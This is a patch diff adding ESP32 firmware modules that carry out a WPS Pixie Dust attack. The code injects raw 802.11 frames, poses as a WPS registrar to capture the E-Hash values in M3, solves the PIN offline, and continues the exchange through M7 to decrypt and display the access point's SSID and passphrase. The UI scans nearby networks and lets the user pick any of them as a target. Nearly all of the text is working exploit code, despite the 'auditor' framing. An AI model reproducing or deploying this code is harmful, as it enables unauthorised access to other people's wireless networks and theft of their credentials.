++        tlv_bytes(&w, ATTR_PRIMARY_DEV_TYPE, pdt, 8);
++    }
++    tlv_str(&w, ATTR_DEV_NAME, "ESP32");
++    tlv_u8 (&w, ATTR_RF_BANDS, 0x01);
++    tlv_u16(&w, ATTR_ASSOC_STATE, 0x0000);
++    tlv_u16(&w, ATTR_CONFIG_ERROR, 0x0000);
++    tlv_u16(&w, ATTR_DEV_PASSWORD_ID, 0x0000);   /* Default (label) PIN */
++    {
++        uint8_t osv[4] = { 0x80, 0x00, 0x00, 0x00 };
++        tlv_bytes(&w, ATTR_OS_VERSION, osv, 4);
++    }
++
++    if (w.len > cap) return 0;
++
++    /* Authenticator = first 8 bytes of HMAC-AuthKey(M1 || M2*) */
++    uint8_t hash[32];
++    const uint8_t *parts[2] = { m1, out };
++    size_t plen[2] = { m1_len, w.len };
++    wps_hmac_sha256_v(s->authkey, 32, 2, parts, plen, hash);
++    tlv_bytes(&w, ATTR_AUTHENTICATOR, hash, 8);
++
++    return (w.len > cap) ? 0 : w.len;
++}
++
++/* ---------------- M4 / M6 ----------------
++ * R-HashN = HMAC-AuthKey( R-SN || PSKN || PKE || PKR )
++ * The matching R-SN travels inside Encrypted Settings, which is what lets the
++ * enrollee verify we really know the PIN and move on toward M7.
++ */
++static void r_hash(const wpsr_session_t *s, const uint8_t *r_sn,
++                   const uint8_t *pskn, uint8_t out[32])
++{
++    static uint8_t buf[WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_DH_LEN * 2];
++    memcpy(buf, r_sn, WPS_SECRET_NONCE_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN, pskn, WPS_PSK_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN, s->pke, WPS_DH_LEN);
++    memcpy(buf + WPS_SECRET_NONCE_LEN + WPS_PSK_LEN + WPS_DH_LEN,
++           s->dh.pubkey, WPS_DH_LEN);
++    wps_hmac_sha256(s->authkey, 32, buf, sizeof buf, out);
++}
++
++/* Build M4 or M6: the only difference is the message type and which R-SN
++ * goes into the encrypted blob. `prev` is the message we last received,
++ * needed for the Authenticator. */
++static size_t build_m4_m6(wpsr_session_t *s, uint8_t msg_type,
++                          const uint8_t *r_sn, uint16_t snonce_attr,
++                          const uint8_t *r_hash1, const uint8_t *r_hash2,
++                          const uint8_t *prev, size_t prev_len,
++                          uint8_t *out, size_t cap)
++{
++    tlvw_t w = { out, cap, 0 };
++
++    tlv_u8(&w, ATTR_VERSION, 0x10);
++    tlv_u8(&w, ATTR_MSG_TYPE, msg_type);
++    tlv_bytes(&w, ATTR_ENROLLEE_NONCE, s->e_nonce, 16);
++    if (msg_type == WPS_M4) {
++        tlv_bytes(&w, ATTR_R_HASH1, r_hash1, 32);
++        tlv_bytes(&w, ATTR_R_HASH2, r_hash2, 32);
++    }
++
++    /* encrypted settings carrying R-SN */
++    uint8_t inner[32];
++    tlvw_t iw = { inner, sizeof inner, 0 };
++    tlv_bytes(&iw, snonce_attr, r_sn, WPS_SECRET_NONCE_LEN);
++    if (iw.len > sizeof inner) return 0;
++
++    uint8_t enc[128];
++    size_t enc_len = 0;
++    if (!wps_encrypt_settings(s->keywrapkey, s->authkey, inner, iw.len,
++                              enc, sizeof enc, &enc_len)) return 0;
++    tlv_bytes(&w, ATTR_ENCR_SETTINGS, enc, (uint16_t)enc_len);
++
++    if (w.len > cap) return 0;
++
++    /* Authenticator = first 8 bytes of HMAC-AuthKey(prev_msg || this_msg_so_far) */
++    uint8_t hash[32];
++    const uint8_t *parts[2] = { prev, out };
++    size_t plen[2] = { prev_len, w.len };
++    wps_hmac_sha256_v(s->authkey, 32, 2, parts, plen, hash);
++    tlv_bytes(&w, ATTR_AUTHENTICATOR, hash, 8);
++
++    return (w.len > cap) ? 0 : w.len;
++}
++
++/* ---------------- helpers ---------------- */
++static bool tx(const uint8_t *f, size_t n)
++{
++    esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, f, (int)n, false);
++    if (e != ESP_OK) {
++        ESP_LOGE(TAG, "80211_tx failed: %s", esp_err_to_name(e));
++        return false;
++    }
++    return true;
++}
++
++/* Pull the EAPOL payload out of a received data frame. */
++static const uint8_t *eapol_of(const uint8_t *f, int len, int *out_len)
++{
++    uint8_t type    = (f[0] >> 2) & 0x03;
++    uint8_t subtype = (f[0] >> 4) & 0x0f;
++    if (type != 2) return NULL;                     /* not a data frame */
++
++    int hdr = 24;
++    if (subtype & 0x08) hdr += 2;                   /* QoS control */
++    if ((f[1] & 0x03) == 0x03) hdr += 6;            /* 4-address frame */
++    if (len < hdr + 8 + 4) return NULL;
++
++    const uint8_t *p = f + hdr;
++    if (!(p[0] == 0xaa && p[1] == 0xaa && p[2] == 0x03 &&
++          p[6] == 0x88 && p[7] == 0x8e)) return NULL;
++    p += 8;
++    *out_len = len - hdr - 8;
++    return p;
++}
++
++/* ---------------- the exchange ---------------- */
++wpsr_err_t wpsr_run(const wpsr_target_t *t, wpsr_session_t *s,
++                    pixie_ctx_t *pc, pixie_mode_t *mode_out,
++                    wpsr_cred_t *cred)
++{
++    static uint8_t frame[1600];
++    static uint8_t eapol[1500];
++    static uint8_t m1_raw[1024];
++    static uint8_t m2_raw[1024];
++    static uint8_t last_rx[1024];     /* most recent received WPS msg, for Authenticator */
++    static uint8_t plain[512];
++    static rxpkt_t pkt;          /* 1 KB: keep it off the stack */
++    size_t m1_len = 0, last_rx_len = 0;
++    wpsr_err_t rc = WPSR_ERR_NO_M1;
++
++    /* our half of the PIN proof, only used when continuing past M3 */
++    uint8_t r_s1[16], r_s2[16], r_hash1[32], r_hash2[32];
++    esp_fill_random(r_s1, 16);
++    esp_fill_random(r_s2, 16);
++
++    if (cred) memset(cred, 0, sizeof *cred);
++    memset(s, 0, sizeof *s);
++    esp_wifi_get_mac(WIFI_IF_STA, s_our_mac);
++    memcpy(s_bssid, t->bssid, 6);
++
++    esp_fill_random(s->r_nonce, 16);
++    esp_fill_random(s->uuid_r, 16);
++    if (!wps_dh_generate(&s->dh)) return WPSR_ERR_TX;
++
++    if (!s_rxq) s_rxq = xQueueCreate(8, sizeof(rxpkt_t));
++    xQueueReset(s_rxq);
++
++    wifi_promiscuous_filter_t filt = {
++        .filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA
++    };
++    esp_wifi_set_promiscuous_filter(&filt);
++    esp_wifi_set_promiscuous_rx_cb(promisc_cb);
++    esp_wifi_set_promiscuous(true);
++    esp_wifi_set_channel(t->channel, WIFI_SECOND_CHAN_NONE);
++
++    /* --- 1. open authentication --- */
++    bool authed = false;
++    for (int try = 0; try < 5 && !authed; try++) {
++        size_t n = build_auth_req(frame, t->bssid, s_our_mac);
++        if (!tx(frame, n)) { rc = WPSR_ERR_TX; goto out; }
++
++        TickType_t end = xTaskGetTickCount() + pdMS_TO_TICKS(300);
++        while (xTaskGetTickCount() < end) {
++            if (xQueueReceive(s_rxq, &pkt, pdMS_TO_TICKS(50)) != pdTRUE) continue;
++            if (((pkt.data[0] >> 4) & 0x0f) == 0x0b && pkt.len >= 30) {
++                uint16_t st = (uint16_t)(pkt.data[28] | (pkt.data[29] << 8));
++                if (st == 0) { authed = true; break; }
++            }
++        }
++    }
++    if (!authed) { rc = WPSR_ERR_AUTH; goto out; }
++    ESP_LOGW(TAG, "authenticated");
++
++    /* --- 2. association --- */
++    bool assoced = false;
++    for (int try = 0; try < 5 && !assoced; try++) {
++        size_t n = build_assoc_req(frame, t->bssid, s_our_mac, t->ssid);
++        if (!tx(frame, n)) { rc = WPSR_ERR_TX; goto out; }
++
++        TickType_t end = xTaskGetTickCount() + pdMS_TO_TICKS(400);
++        while (xTaskGetTickCount() < end) {
++            if (xQueueReceive(s_rxq, &pkt, pdMS_TO_TICKS(50)) != pdTRUE) continue;
++            if (((pkt.data[0] >> 4) & 0x0f) == 0x01 && pkt.len >= 30) {
++                uint16_t st = (uint16_t)(pkt.data[26] | (pkt.data[27] << 8));
++                if (st == 0) { assoced = true; break; }
++            }
++        }
++    }
++    if (!assoced) { rc = WPSR_ERR_ASSOC; goto out; }
++    ESP_LOGW(TAG, "associated");
++
++    /* --- 3. EAPOL-Start, then drive the EAP exchange --- */
++    {
++        size_t el = build_eapol_start(eapol);
++        size_t n = build_eapol(frame, t->bssid, s_our_mac, eapol, el);
++        if (!tx(frame, n)) { rc = WPSR_ERR_TX; goto out; }
++    }
++
++    TickType_t deadline = xTaskGetTickCount() + pdMS_TO_TICKS(8000);
++    bool sent_identity = false, sent_m2 = false;
++
++    while (xTaskGetTickCount() < deadline) {
++        if (xQueueReceive(s_rxq, &pkt, pdMS_TO_TICKS(100)) != pdTRUE) continue;
++
++        int elen = 0;
++        const uint8_t *e = eapol_of(pkt.data, pkt.len, &elen);
++        if (!e || elen < 4) continue;
++        if (e[1] != 0x00) continue;                       /* want an EAP packet */
++        if (elen < 8) continue;
++
++        const uint8_t *eap = e + 4;
++        int eap_avail = elen - 4;
++
++        /*
++         * Use the DECLARED lengths, not the captured frame length.
++         * esp_wifi promiscuous rx_ctrl.sig_len includes the 4-byte FCS (and the
++         * radio may pad), so sizing the WPS blob from it left 4 trailing bytes
++         * inside the message. TLV lookups tolerated that - the walker stops at
++         * the first attribute that would overrun - but the M2 Authenticator is
++         * an HMAC over M1's raw bytes, so those 4 bytes made every M2 fail with
++         * "Incorrect Authenticator" and the AP never sent M3.
++         */
++        int eap_len = eap_avail;
++        int eapol_declared = (e[2] << 8) | e[3];          /* EAPOL body length */
++        if (eapol_declared > 0 && eapol_declared <= eap_avail)
++            eap_len = eapol_declared;
++        if (eap_len >= 4) {
++            int eap_declared = (eap[2] << 8) | eap[3];    /* EAP packet length */
++            if (eap_declared >= 4 && eap_declared <= eap_len)
++                eap_len = eap_declared;
++        }
++        if (eap_len < 5) continue;
++        uint8_t code = eap[0], eap_id = eap[1], etype = eap[4];
++
++        if (code != 0x01) continue;                       /* only EAP-Requests */
++
++        /* 3a. Identity request -> answer as a Registrar */
++        if (etype == EAP_TYPE_IDENTITY && !sent_identity) {
++            size_t el = build_eap_identity_resp(eapol, eap_id);
++            size_t n = build_eapol(frame, t->bssid, s_our_mac, eapol, el);
++            if (!tx(frame, n)) { rc = WPSR_ERR_TX; goto out; }
++            sent_identity = true;
++            ESP_LOGW(TAG, "identity sent (registrar)");
++            continue;
++        }
++
++        /* 3b. Expanded WSC messages */
++        if (etype == EAP_TYPE_EXPANDED && eap_len >= 14) {
++            uint8_t opcode = eap[12];
++            const uint8_t *wps = eap + 14;
++            int wps_len = eap_len - 14;
++            if (wps_len < 0) continue;
++
++            if (opcode == WSC_Start) continue;            /* nothing to do */
++            if (opcode != WSC_MSG) continue;
++
++            uint16_t l = 0;
++            const uint8_t *mt = tlv_find(wps, wps_len, ATTR_MSG_TYPE, &l);
++            if (!mt || l != 1) continue;
++
++            if (mt[0] == WPS_M2D) { rc = WPSR_ERR_M2D; goto out; }
++
++            /* keep the raw message: the next Authenticator is computed over it */
++            if (wps_len <= (int)sizeof last_rx) {
++                memcpy(last_rx, wps, wps_len);
++                last_rx_len = (size_t)wps_len;
++            }
++
++            /* ---- M1: PKE + E-Nonce + enrollee MAC ---- */
++            if (mt[0] == WPS_M1 && !sent_m2) {
++                const uint8_t *pke = tlv_find(wps, wps_len, ATTR_PUBLIC_KEY, &l);
++                if (!pke || l != WPS_DH_LEN) continue;
++                memcpy(s->pke, pke, WPS_DH_LEN);
++
++                const uint8_t *en = tlv_find(wps, wps_len, ATTR_ENROLLEE_NONCE, &l);
++                if (!en || l != 16) continue;
++                memcpy(s->e_nonce, en, 16);
++
++                const uint8_t *me = tlv_find(wps, wps_len, ATTR_MAC_ADDR, &l);
++                memcpy(s->mac_e, (me && l == 6) ? me : t->bssid, 6);
++
++                const uint8_t *ue = tlv_find(wps, wps_len, ATTR_UUID_E, &l);
++                if (ue && l == 16) memcpy(s->uuid_e, ue, 16);
++
++                if (wps_len > (int)sizeof m1_raw) continue;
++                memcpy(m1_raw, wps, wps_len);
++                m1_len = (size_t)wps_len;
++                ESP_LOGW(TAG, "M1 received");
++
++                /* derive AuthKey from the DH shared secret */
++                uint8_t shared[WPS_DH_LEN];
++                if (!wps_dh_shared(&s->dh, s->pke, shared)) { rc = WPSR_ERR_TX; goto out; }
++                px_wps_derive_keys(shared, s->e_nonce, s->mac_e, s->r_nonce,
++                                s->authkey, s->keywrapkey, s->emsk);
++
++                /* --- diagnostics: compare these against hostapd -K --- */
++                ESP_LOGI(TAG, "DIAG m1_len=%u (hostapd should say 391)", (unsigned)m1_len);
++                ESP_LOGI(TAG, "DIAG e_nonce:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, s->e_nonce, 16, ESP_LOG_INFO);
++                ESP_LOGI(TAG, "DIAG mac_e:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, s->mac_e, 6, ESP_LOG_INFO);
++                ESP_LOGI(TAG, "DIAG r_nonce:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, s->r_nonce, 16, ESP_LOG_INFO);
++                ESP_LOGI(TAG, "DIAG authkey:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, s->authkey, 32, ESP_LOG_INFO);
++                ESP_LOGI(TAG, "DIAG m1_raw first 16:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, m1_raw, 16, ESP_LOG_INFO);
++                ESP_LOGI(TAG, "DIAG m1_raw last 16:");
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, m1_raw + (m1_len > 16 ? m1_len - 16 : 0), 16, ESP_LOG_INFO);
++
++                size_t m2l = build_m2(s, m1_raw, m1_len, m2_raw, sizeof m2_raw);
++                if (!m2l) { rc = WPSR_ERR_TX; goto out; }
++
++                size_t el = build_eap_wsc(eapol, eap_id, WSC_MSG, m2_raw, m2l);
++                size_t n = build_eapol(frame, t->bssid, s_our_mac, eapol, el);
++                if (!tx(frame, n)) { rc = WPSR_ERR_TX; goto out; }
++                sent_m2 = true;
++                ESP_LOGI(TAG, "DIAG m2_len=%u, authenticator (last 8 bytes):", (unsigned)m2l);
++                ESP_LOG_BUFFER_HEX_LEVEL(TAG, m2_raw + m2l - 8, 8, ESP_LOG_INFO);
++                /* M3 should follow; extend our patience a little */
++                deadline = xTaskGetTickCount() + pdMS_TO_TICKS(6000);
++                continue;
++            }
++
++            /* ---- M3: the E-Hash leak ---- */
++            if (mt[0] == WPS_M3) {
++                const uint8_t *h1 = tlv_find(wps, wps_len, ATTR_E_HASH1, &l);
++                if (!h1 || l != 32) continue;
++                const uint8_t *h2 = tlv_find(wps, wps_len, ATTR_E_HASH2, &l);
++                if (!h2 || l != 32) continue;
++                memcpy(s->e_hash1, h1, 32);
++                memcpy(s->e_hash2, h2, 32);
++                s->have_m3 = true;
++                ESP_LOGI(TAG, "M3 received - E-Hash1/E-Hash2 captured");
++
++                if (!cred) { rc = WPSR_OK; goto out; }  /* caller wants M3 only */
++
++                /* Solve the PIN right here so we can answer M4 before the AP
++                 * gives up on this EAP session. */
++                wpsr_to_pixie(s, pc);
++                pixie_mode_t m = pixie_solve(pc);
++                if (mode_out) *mode_out = m;
++                if (m == PIXIE_NONE) {
++                    ESP_LOGW(TAG, "M3 captured but no weak nonce");
++                    rc = WPSR_OK;        /* not vulnerable, but the exchange worked */
++                    goto out;
++                }
++                ESP_LOGI(TAG, "PIN %s via %s - continuing to M7",
++                         pc->pin, pixie_mode_name(m));
++
++                r_hash(s, r_s1, pc->psk1, r_hash1);
++                r_hash(s, r_s2, pc->psk2, r_hash2);
++
++                size_t n4 = build_m4_m6(s, WPS_M4, r_s1, ATTR_R_SNONCE1,
++                                        r_hash1, r_hash2,
++                                        last_rx, last_rx_len,
++                                        m2_raw, sizeof m2_raw);
++                if (!n4) { rc = WPSR_ERR_TX; goto out; }
++                size_t el = build_eap_wsc(eapol, eap_id, WSC_MSG, m2_raw, n4);
++                if (!tx(frame, build_eapol(frame, t->bssid, s_our_mac, eapol, el))) {
++                    rc = WPSR_ERR_TX; goto out;
++                }
++                ESP_LOGI(TAG, "M4 sent");
++                deadline = xTaskGetTickCount() + pdMS_TO_TICKS(6000);
++                continue;
++            }
++
++            /* ---- M5: enrollee proved its first half; answer with M6 ---- */
++            if (mt[0] == WPS_M5 && cred) {
++                size_t n6 = build_m4_m6(s, WPS_M6, r_s2, ATTR_R_SNONCE2,
++                                        NULL, NULL,
++                                        last_rx, last_rx_len,
++                                        m2_raw, sizeof m2_raw);
++                if (!n6) { rc = WPSR_ERR_TX; goto out; }
++                size_t el = build_eap_wsc(eapol, eap_id, WSC_MSG, m2_raw, n6);
++                if (!tx(frame, build_eapol(frame, t->bssid, s_our_mac, eapol, el))) {
++                    rc = WPSR_ERR_TX; goto out;
++                }
++                ESP_LOGI(TAG, "M5 received, M6 sent");
++                deadline = xTaskGetTickCount() + pdMS_TO_TICKS(6000);
++                continue;
++            }
++
++            /* ---- M7: carries the AP's own credential ---- */
++            if (mt[0] == WPS_M7 && cred) {
++                const uint8_t *es = tlv_find(wps, wps_len, ATTR_ENCR_SETTINGS, &l);
++                if (!es) { rc = WPSR_ERR_NO_M3; goto out; }
++
++                size_t plen2 = 0;
++                if (!wps_decrypt_settings(s->keywrapkey, s->authkey, es, l,
++                                          plain, &plen2)) {
++                    ESP_LOGE(TAG, "M7 decrypt/KWA failed");
++                    rc = WPSR_ERR_NO_M3; goto out;
++                }
++
++                uint16_t kl = 0;
++                const uint8_t *nk = tlv_find(plain, plen2, ATTR_NETWORK_KEY, &kl);
++                const uint8_t *sd = tlv_find(plain, plen2, ATTR_SSID, &l);
++                if (cred) {
++                    if (nk && kl < sizeof cred->psk) {
++                        memcpy(cred->psk, nk, kl);
++                        cred->psk[kl] = 0;
++                    }
++                    if (sd && l < sizeof cred->ssid) {
++                        memcpy(cred->ssid, sd, l);
++                        cred->ssid[l] = 0;
++                    } else {
++                        strlcpy(cred->ssid, t->ssid, sizeof cred->ssid);
++                    }
++                    const uint8_t *at = tlv_find(plain, plen2, ATTR_AUTH_TYPE, &l);
++                    if (at && l == 2) cred->auth_type = (uint16_t)((at[0] << 8) | at[1]);
++                    cred->valid = (nk != NULL);
++                }
++                ESP_LOGI(TAG, "M7 received - credential recovered");
++                rc = WPSR_OK;
++                goto out;
++            }
++        }
++    }
++
++    if (!sent_identity)      rc = WPSR_ERR_EAP;
++    else if (!sent_m2)       rc = WPSR_ERR_NO_M1;
++    else                     rc = WPSR_ERR_NO_M3;
++
++out:
++    esp_wifi_set_promiscuous(false);
++    esp_wifi_set_promiscuous_rx_cb(NULL);
++    return rc;
++}
++
++wpsr_err_t wpsr_collect_m3(const wpsr_target_t *t, wpsr_session_t *s)
++{
++    static pixie_ctx_t tmp;
++    return wpsr_run(t, s, &tmp, NULL, NULL);
++}
++
++void wpsr_to_pixie(const wpsr_session_t *s, pixie_ctx_t *c)
++{
++    memset(c, 0, sizeof *c);
++    memcpy(c->pke,     s->pke,     WPS_DH_LEN);
++    memcpy(c->pkr,     s->dh.pubkey, WPS_DH_LEN);
++    memcpy(c->e_hash1, s->e_hash1, 32);
++    memcpy(c->e_hash2, s->e_hash2, 32);
++    memcpy(c->authkey, s->authkey, 32);
++    memcpy(c->e_nonce, s->e_nonce, 16);
++}
++
++const char *wpsr_err_str(wpsr_err_t e)
++{
++    switch (e) {
++    case WPSR_OK:          return "ok";
++    case WPSR_ERR_AUTH:    return "no auth reply";
++    case WPSR_ERR_ASSOC:   return "assoc failed";
++    case WPSR_ERR_EAP:     return "no EAP start";
++    case WPSR_ERR_NO_M1:   return "no M1";
++    case WPSR_ERR_NO_M3:   return "no M3 (locked?)";
++    case WPSR_ERR_M2D:     return "AP sent M2D";
++    case WPSR_ERR_TX:      return "inject failed";
++    default:               return "?";
++    }
++}
+diff --git a/src/modules/wifi/pixie/wps_reg.h b/src/modules/wifi/pixie/wps_reg.h
+new file mode 100644
+index 00000000..4375433f
+--- /dev/null
++++ b/src/modules/wifi/pixie/wps_reg.h
+@@ -0,0 +1,105 @@
++/*
++ * wps_reg.h - WPS external-registrar exchange over raw 802.11.
++ *
++ * ESP-IDF exposes WPS only as an *enrollee* (esp_wifi_wps_enable accepts just
++ * WPS_TYPE_PBC/WPS_TYPE_PIN, and esp_wps.h even defines ESP_ERR_WIFI_REGISTRAR
++ * = "WPS registrar is not supported"). As an enrollee we would send M1 and leak
++ * our *own* E-Hash1/E-Hash2, which is useless for auditing an AP.
++ *
++ * Pixie Dust needs the opposite: we must be the Registrar so the AP acts as the
++ * Enrollee and discloses E-Hash1/E-Hash2 in M3 before it validates anything.
++ * So this module drives the exchange itself:
++ *
++ *   STA -> AP  802.11 Authentication (open)
++ *   STA -> AP  802.11 Association request (+ WPS IE, Request Type = Registrar)
++ *   STA -> AP  EAPOL-Start
++ *   AP  -> STA EAP-Request/Identity
++ *   STA -> AP  EAP-Response/Identity "WFA-SimpleConfig-Registrar-1-0"
++ *   AP  -> STA EAP-Request/WSC_MSG  M1   (PKE, E-Nonce, enrollee MAC)
++ *   STA -> AP  EAP-Response/WSC_MSG M2   (PKR, R-Nonce, Authenticator)
++ *   AP  -> STA EAP-Request/WSC_MSG  M3   <-- E-Hash1 / E-Hash2, the leak
++ *
++ * TX uses esp_wifi_80211_tx(); RX uses promiscuous mode. Injecting *data*
++ * frames requires overriding ieee80211_raw_frame_sanity_check (see
++ * raw_tx_patch.c) because the stock check rejects them.
++ */
++#pragma once
++#include <stdbool.h>
++#include <stdint.h>
++#include "pixie.h"
++#include "wps_crypto.h"
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++typedef enum {
++    WPSR_OK = 0,
++    WPSR_ERR_AUTH,        /* no 802.11 authentication response   */
++    WPSR_ERR_ASSOC,       /* no / rejected association response  */
++    WPSR_ERR_EAP,         /* no EAP identity request             */
++    WPSR_ERR_NO_M1,       /* AP never sent M1                    */
++    WPSR_ERR_NO_M3,       /* M2 rejected or no M3 (not vulnerable / locked) */
++    WPSR_ERR_M2D,         /* AP replied M2D: refuses to enroll us */
++    WPSR_ERR_TX,          /* raw injection refused by the driver */
++} wpsr_err_t;
++
++typedef struct {
++    uint8_t  bssid[6];
++    uint8_t  channel;
++    char     ssid[33];
++} wpsr_target_t;
++
++typedef struct {
++    /* harvested from M1 */
++    uint8_t pke[WPS_DH_LEN];
++    uint8_t e_nonce[16];
++    uint8_t uuid_e[16];
++    uint8_t mac_e[6];
++    /* ours */
++    uint8_t r_nonce[16];
++    uint8_t uuid_r[16];
++    wps_dh_t dh;
++    uint8_t authkey[32];
++    uint8_t keywrapkey[WPS_KEYWRAPKEY_LEN];
++    uint8_t emsk[WPS_EMSK_LEN];
++    /* harvested from M3 */
++    uint8_t e_hash1[32];
++    uint8_t e_hash2[32];
++    bool    have_m3;
++} wpsr_session_t;
++
++/* The AP's own credential, as disclosed in M7. */
++typedef struct {
++    char     ssid[33];
++    char     psk[65];
++    uint16_t auth_type;
++    bool     valid;
++} wpsr_cred_t;
++
++/*
++ * Drive a registrar session.
++ *
++ * cred == NULL : stop once M3 arrives; `pc` then holds what pixie_solve needs.
++ * cred != NULL : on M3 the PIN is solved in-line and the SAME EAP session
++ *                continues M4 -> M6 -> M7, filling `cred` with the AP's SSID and
++ *                passphrase. Staying in-session matters: a second association
++ *                made hostapd restart EAP and the follow-up never saw M1. The
++ *                zero-nonce solve takes ~3 s, inside the AP's 5 s EAP
++ *                retransmit window; a slow mode will simply time out and the
++ *                recovered PIN is still reported.
++ */
++wpsr_err_t wpsr_run(const wpsr_target_t *t, wpsr_session_t *s,
++                    pixie_ctx_t *pc, pixie_mode_t *mode_out,
++                    wpsr_cred_t *cred);
++
++/* Run the exchange up to M3. On WPSR_OK, `s` holds everything pixie_solve needs. */
++wpsr_err_t wpsr_collect_m3(const wpsr_target_t *t, wpsr_session_t *s);
++
++/* Fill a pixie context from a completed session. */
++void wpsr_to_pixie(const wpsr_session_t *s, pixie_ctx_t *c);
++
++const char *wpsr_err_str(wpsr_err_t e);
++
++#ifdef __cplusplus
++}
++#endif
+diff --git a/src/modules/wifi/wps_pixie.cpp b/src/modules/wifi/wps_pixie.cpp
+new file mode 100644
+index 00000000..aa1e6dc4
+--- /dev/null
++++ b/src/modules/wifi/wps_pixie.cpp
+@@ -0,0 +1,180 @@
++// EmbedLink: WPS Pixie-Dust auditor UI (see wps_pixie.h). Runs the ported registrar + solver on
++// Bruce's radio. The engine lives in src/modules/wifi/pixie/ (plain C, from the pixielab firmware).
++#ifdef EMBEDLINK
++#include "wps_pixie.h"
++#include "core/display.h"
++#include "core/mykeyboard.h"
++#include "core/utils.h"
++#include "core/wifi/wifi_common.h"
++#include <WiFi.h>
++#include <esp_wifi.h>
++#include <globals.h>
++
++extern "C" {
++#include "pixie/wps_reg.h"
++#include "pixie/pixie.h"
++#include "pixie/wps_crypto.h"
++}
++
++// --- shared state between the UI and the worker task (the exchange has deep stack frames, so it runs
++// on its own 24 KB task rather than on Bruce's UI loop). ---
++static wpsr_target_t s_tgt;
++static volatile bool s_done;
++static wpsr_err_t s_err;
++static pixie_mode_t s_mode;
++static wpsr_cred_t s_cred;
++static char s_pin[WPS_PIN_LEN + 1];
++static bool s_cryptoOk = false;
++
++static void pixieTask(void *) {
++    static wpsr_session_t sess; // large structs: keep them off the stack
++    static pixie_ctx_t pc;
++    memset(&s_cred, 0, sizeof s_cred);
++    s_pin[0] = 0;
++    pixie_mode_t m = PIXIE_NONE;
++    wpsr_err_t e = wpsr_run(&s_tgt, &sess, &pc, &m, &s_cred);
++    s_err = e;
++    s_mode = m;
++    if (m != PIXIE_NONE) {
++        strncpy(s_pin, pc.pin, WPS_PIN_LEN);
++        s_pin[WPS_PIN_LEN] = 0;
++    }
++    s_done = true;
++    vTaskDelete(NULL);
++}
++
++static void showResult() {
++    drawMainBorder();
++    tft.setTextSize(FM);
++    padprintln("");
++    if (!s_done) {
++        tft.setTextColor(TFT_RED);
++        padprintln(" TIMED OUT");
++        tft.setTextColor(bruceConfig.priColor);
++        padprintln("");
++        padprintln(" The AP did not finish the exchange.");
++    } else if (s_err == WPSR_OK && s_cred.valid) {
++        tft.setTextColor(TFT_GREEN);
++        padprintln(" VULNERABLE");
++        tft.setTextColor(bruceConfig.priColor);
++        padprintln("");
++        padprintln(" SSID: " + String(s_cred.ssid));
++        padprintln(" PASS: " + String(s_cred.psk));
++        if (s_pin[0]) padprintln(" PIN:  " + String(s_pin) + " (" + pixie_mode_name(s_mode) + ")");
++    } else if (s_mode != PIXIE_NONE) {
++        tft.setTextColor(TFT_GREEN);
++        padprintln(" VULNERABLE (PIN only)");
++        tft.setTextColor(bruceConfig.priColor);
++        padprintln("");
++        padprintln(" PIN:  " + String(s_pin));
++        padprintln(" via " + String(pixie_mode_name(s_mode)));
++        padprintln(" (no password returned in M7)");
++    } else {
++        tft.setTextColor(TFT_RED);
++        padprintln(" NOT VULNERABLE");
++        tft.setTextColor(bruceConfig.priColor);
++        padprintln("");
++        padprintln(" Stopped at: " + String(wpsr_err_str(s_err)));
++    }
++    tft.setTextColor(bruceConfig.priColor);
++    padprintln("");
++    padprintln(" Press " + String(BTN_ALIAS) + " to continue");
++    delay(300);
++    while (!check(SelPress) && !check(EscPress)) vTaskDelay(50 / portTICK_PERIOD_MS);
++}
++
++static void runAttack() {
++    s_done = false;
++    drawMainBorder();
++    printTitle("Pixie-Dust");
++    padprintln("");
++    padprintln(" Target: " + String(s_tgt.ssid));
++    padprintln(" Channel: " + String(s_tgt.channel));
++    padprintln("");
++    padprintln(" Auditing (auth > assoc > M1..M7)");
++    padprintln(" Please wait, do not move away...");
++
++    TaskHandle_t th = nullptr;
++    // pinned to core 1 (Bruce's app core); the exchange is Wi-Fi/time-bound, ~15 s worst case.
++    if (xTaskCreatePinnedToCore(pixieTask, "pixie", 24576, nullptr, 2, &th, 1) != pdPASS) {
++        displayError("Out of memory for the audit", true);
++        return;
++    }
++
++    uint32_t t0 = millis();
++    int dots = 0;
++    int y = tftHeight - BORDER_PAD_X - LH * FP;
++    while (!s_done) {
++        String s = " working";
++        for (int i = 0; i < (dots % 4); i++) s += ".";
++        s += "   (" + String((millis() - t0) / 1000) + "s)";
++        tft.fillRect(BORDER_PAD_X, y, tftWidth - 2 * BORDER_PAD_X, LH * FP, bruceConfig.bgColor);
++        tft.setTextColor(bruceConfig.priColor);
++        tft.drawString(s, BORDER_PAD_X, y);
++        dots++;
++        vTaskDelay(250 / portTICK_PERIOD_MS);
++        if (millis() - t0 > 40000) break; // safety net; the task frees itself when wpsr_run returns
++    }
++    showResult();
++}
++
++static void selectTargetAndRun() {
++    WiFi.mode(WIFI_MODE_STA);
++    WiFi.disconnect(false, true);
++    vTaskDelay(100 / portTICK_PERIOD_MS);
++
++    displayTextLine("Scanning Wi-Fi...");
++    int n = WiFi.scanNetworks(false, true);
++    if (n <= 0) {
++        displayError("No networks found", true);
++        return;
++    }
++
++    std::vector<Option> options;
++    for (int i = 0; i < n; i++) {
++        String ssid = WiFi.SSID(i);
++        if (ssid.isEmpty()) continue; // assoc needs a real SSID; skip hidden
++        uint8_t ch = (uint8_t)WiFi.channel(i);
++        int rssi = WiFi.RSSI(i);
++        String label = ssid + "  ch" + String(ch) + " " + String(rssi) + "dBm";
++        options.push_back(Option(label, [i]() {
++            memset(&s_tgt, 0, sizeof s_tgt);
++            strncpy(s_tgt.ssid, WiFi.SSID(i).c_str(), sizeof(s_tgt.ssid) - 1);
++            s_tgt.channel = (uint8_t)WiFi.channel(i);
++            memcpy(s_tgt.bssid, WiFi.BSSID(i), 6);
++        }));
++    }
++    if (options.empty()) {
++        displayError("Only hidden APs found", true);
++        return;
++    }
